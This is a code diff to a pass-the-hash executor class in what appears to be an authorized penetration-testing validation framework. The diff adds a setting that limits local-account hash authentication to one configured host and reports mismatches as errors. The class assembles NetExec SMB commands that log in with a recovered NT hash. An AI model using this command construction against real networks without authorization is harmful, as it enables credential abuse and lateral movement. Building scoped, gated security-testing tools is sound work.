@@ -23,6 +23,7 @@ class PassTheHashExecutor(ValidationExecutor):
     terminal_kind = "authn_success"
     mutating = False
     verified_recipe = True  # an authorized lab member host: SAM RID-500 hash reauthenticated over SMB
+    accepts_local_auth = True
     pre = frozenset({states.S_NT_HASH_CREDS})
     eff = frozenset({states.local_admin_for("<target>")})
     recipe_ref = ("nxc smb <target_host> -d <realm>/--local-auth -u <account> "
@@ -51,6 +52,9 @@ class PassTheHashExecutor(ValidationExecutor):
         return ["nxc smb <target_host> <recovered NT hash> (independent SMB login)"]
 
     def _auth(self, ctx: ExecutorContext, host: str) -> tuple[list[str], str, str] | None:
+        local_host = ctx.config.local_auth_host
+        if local_host and local_host.casefold().rstrip(".") != host.casefold().rstrip("."):
+            return None
         caps = ctx.input_caps or {}
         nt_hash = caps.get("nt_hash") or ctx.config.nt_hash
         principal = caps.get("principal") or ctx.config.username or ""
@@ -58,7 +62,10 @@ class PassTheHashExecutor(ValidationExecutor):
             return None
         if not isinstance(principal, str) or not principal:
             return None
-        if "\\" in principal:
+        if local_host:
+            realm = ctx.config.local_auth_realm or ""
+            account = principal.rsplit("\\", 1)[-1].split("@", 1)[0]
+        elif "\\" in principal:
             realm, account = principal.rsplit("\\", 1)
         elif "@" in principal:
             account, realm = principal.rsplit("@", 1)
@@ -68,7 +75,7 @@ class PassTheHashExecutor(ValidationExecutor):
             return None
         identity = ctx.config.resolve_target_identity(host)
         netbios = (identity.get("netbios") or identity.get("host_id") or "").casefold()
-        local = realm.casefold() == netbios
+        local = bool(local_host) or realm.casefold() == netbios
         auth = ["--local-auth"] if local else ["-d", realm]
         return (["nxc", "smb", host, *auth, "-u", account, "-H", nt_hash],
                 realm, account)
@@ -92,7 +99,10 @@ class PassTheHashExecutor(ValidationExecutor):
             gate.update(classifier="approved", op="pass_the_hash")
         auth = self._auth(ctx, host)
         if auth is None:
-            artifact["errors"].append("missing_nt_hash_auth")
+            artifact["errors"].append(
+                "local_credential_host_mismatch" if ctx.config.local_auth_host
+                and ctx.config.local_auth_host.casefold().rstrip(".") != host.casefold().rstrip(".")
+                else "missing_nt_hash_auth")
             return artifact
         argv, realm, account = auth
         output_dir = Path(ctx.output_dir)
